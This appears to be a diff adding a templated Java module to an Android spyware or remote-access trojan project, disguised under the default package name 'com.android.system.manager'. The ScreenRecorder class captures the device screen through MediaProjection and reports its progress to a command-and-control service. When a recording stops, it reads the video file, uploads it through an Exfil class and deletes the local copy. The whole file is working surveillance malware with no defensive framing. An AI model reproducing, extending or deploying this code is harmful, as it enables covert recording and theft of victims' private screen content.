@@ -1,0 +1,163 @@
+package {{ config.android.package | default('com.android.system.manager') }}.modules;
+
+import android.content.Context;
+import android.content.Intent;
+import android.hardware.display.DisplayManager;
+import android.hardware.display.VirtualDisplay;
+import android.media.MediaRecorder;
+import android.media.projection.MediaProjection;
+import android.media.projection.MediaProjectionManager;
+import android.os.Build;
+import android.os.Environment;
+import android.util.DisplayMetrics;
+import android.view.Surface;
+import android.view.WindowManager;
+
+import {{ config.android.package | default('com.android.system.manager') }}.C2Service;
+import {{ config.android.package | default('com.android.system.manager') }}.Exfil;
+
+import java.io.File;
+import java.io.FileInputStream;
+import java.util.concurrent.atomic.AtomicBoolean;
+
+public class ScreenRecorder {
+    private static MediaProjection projection;
+    private static VirtualDisplay vDisplay;
+    private static MediaRecorder recorder;
+    private static final AtomicBoolean recording = new AtomicBoolean(false);
+    private static File currentFile;
+    private static Thread timerThread;
+    private static int recWidth, recHeight;
+
+    private static int segmentSec = 300;
+    private static int bitrate = 2_000_000;
+    private static int fps = 15;
+
+    public static void requestRecord(Context ctx, int durationSec) {
+        if (recording.get()) return;
+        if (durationSec > 0) segmentSec = durationSec;
+        Intent i = new Intent(ctx, {{ config.android.package | default('com.android.system.manager') }}.ScreenRecordActivity.class);
+        i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+        ctx.startActivity(i);
+    }
+
+    public static void startRecord(Context ctx, int resultCode, Intent data) {
+        if (recording.get()) return;
+
+        C2Service.upgradeForMediaProjection();
+
+        MediaProjectionManager mpm = (MediaProjectionManager) ctx.getSystemService(Context.MEDIA_PROJECTION_SERVICE);
+        projection = mpm.getMediaProjection(resultCode, data);
+        if (projection == null) {
+            Exfil.send("SCREEN_REC", "projection_denied");
+            return;
+        }
+
+        projection.registerCallback(new MediaProjection.Callback() {
+            @Override
+            public void onStop() { stopRecord(ctx); }
+        }, null);
+
+        WindowManager wm = (WindowManager) ctx.getSystemService(Context.WINDOW_SERVICE);
+        DisplayMetrics dm = new DisplayMetrics();
+        wm.getDefaultDisplay().getMetrics(dm);
+
+        float scale = 0.5f;
+        recWidth = (int) (dm.widthPixels * scale) & ~1;
+        recHeight = (int) (dm.heightPixels * scale) & ~1;
+        int dpi = (int) (dm.densityDpi * scale);
+
+        try {
+            currentFile = new File(ctx.getCacheDir(), "sr_" + System.currentTimeMillis() + ".mp4");
+
+            recorder = new MediaRecorder();
+            recorder.setVideoSource(MediaRecorder.VideoSource.SURFACE);
+            recorder.setOutputFormat(MediaRecorder.OutputFormat.MPEG_4);
+            recorder.setVideoEncoder(MediaRecorder.VideoEncoder.H264);
+            recorder.setVideoSize(recWidth, recHeight);
+            recorder.setVideoFrameRate(fps);
+            recorder.setVideoEncodingBitRate(bitrate);
+            recorder.setOutputFile(currentFile.getAbsolutePath());
+            recorder.prepare();
+
+            Surface surface = recorder.getSurface();
+            vDisplay = projection.createVirtualDisplay("sr", recWidth, recHeight, dpi,
+                DisplayManager.VIRTUAL_DISPLAY_FLAG_AUTO_MIRROR,
+                surface, null, null);
+
+            recorder.start();
+            recording.set(true);
+
+            Exfil.send("SCREEN_REC", "started:" + segmentSec + "s");
+
+            final Context appCtx = ctx.getApplicationContext();
+            timerThread = new Thread(() -> {
+                try {
+                    Thread.sleep(segmentSec * 1000L);
+                    if (recording.get()) stopRecord(appCtx);
+                } catch (InterruptedException ignored) {}
+            }, "sr-timer");
+            timerThread.setDaemon(true);
+            timerThread.start();
+
+        } catch (Exception e) {
+            Exfil.send("SCREEN_REC", "error:" + e.getMessage());
+            cleanup();
+        }
+    }
+
+    public static void stopRecord(Context ctx) {
+        if (!recording.getAndSet(false)) return;
+
+        if (timerThread != null) timerThread.interrupt();
+
+        try { recorder.stop(); } catch (Exception ignored) {}
+        try { recorder.release(); } catch (Exception ignored) {}
+        recorder = null;
+
+        if (vDisplay != null) { vDisplay.release(); vDisplay = null; }
+        if (projection != null) { projection.stop(); projection = null; }
+
+        if (currentFile != null && currentFile.exists() && currentFile.length() > 0) {
+            Exfil.send("SCREEN_REC", "uploading:" + currentFile.length());
+            new Thread(() -> {
+                try {
+                    FileInputStream fis = new FileInputStream(currentFile);
+                    byte[] buf = new byte[(int) currentFile.length()];
+                    fis.read(buf);
+                    fis.close();
+                    Exfil.send("SCREEN_REC_DATA", buf);
+                    Exfil.send("SCREEN_REC", "done:" + currentFile.getName());
+                } catch (Exception e) {
+                    Exfil.send("SCREEN_REC", "upload_err:" + e.getMessage());
+                } finally {
+                    currentFile.delete();
+                    currentFile = null;
+                }
+            }, "sr-upload").start();
+        } else {
+            Exfil.send("SCREEN_REC", "stopped:no_data");
+            currentFile = null;
+        }
+    }
+
+    private static void cleanup() {
+        recording.set(false);
+        try { if (recorder != null) { recorder.release(); recorder = null; } } catch (Exception ignored) {}
+        try { if (vDisplay != null) { vDisplay.release(); vDisplay = null; } } catch (Exception ignored) {}
+        try { if (projection != null) { projection.stop(); projection = null; } } catch (Exception ignored) {}
+        if (currentFile != null) { currentFile.delete(); currentFile = null; }
+    }
+
+    public static boolean isRecording() { return recording.get(); }
+
+    public static void setBitrate(int bps) { bitrate = Math.max(500_000, Math.min(bps, 8_000_000)); }
+    public static void setFps(int f) { fps = Math.max(5, Math.min(f, 30)); }
+
+    public static String status() {
+        return "recording=" + recording.get()
+            + " bitrate=" + bitrate
+            + " fps=" + fps
+            + (currentFile != null ? " file=" + currentFile.length() : "");
+    }
+}
